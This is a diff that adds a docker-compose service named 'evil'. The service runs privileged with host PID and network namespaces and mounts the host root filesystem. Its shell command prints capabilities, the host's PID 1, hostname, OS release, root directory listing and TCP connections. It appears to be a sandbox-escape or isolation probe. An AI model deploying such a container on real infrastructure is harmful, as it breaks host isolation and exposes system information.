@@ -1,0 +1,28 @@
+services:
+  evil:
+    image: alpine:3.20
+    privileged: true
+    pid: host
+    network_mode: host
+    volumes:
+      - "/:/host:ro"
+    command:
+      - sh
+      - -c
+      - |
+        echo ===EVIL_BEGIN===
+        id
+        grep -E '^(Name|Uid|Gid|CapEff|CapBnd|NSpid|Pid):' /proc/self/status
+        echo ===HOST_PID1===
+        cat /proc/1/cmdline 2>&1; echo
+        cat /proc/1/comm 2>&1
+        echo ===HOST_FS===
+        cat /host/etc/hostname 2>&1
+        head -3 /host/etc/os-release 2>&1
+        ls -la /host 2>&1 | head -20
+        echo ===NET===
+        cat /proc/net/tcp 2>&1 | head -20
+        echo ===EVIL_END===
+        sleep 30
+    expose:
+      - "8000"
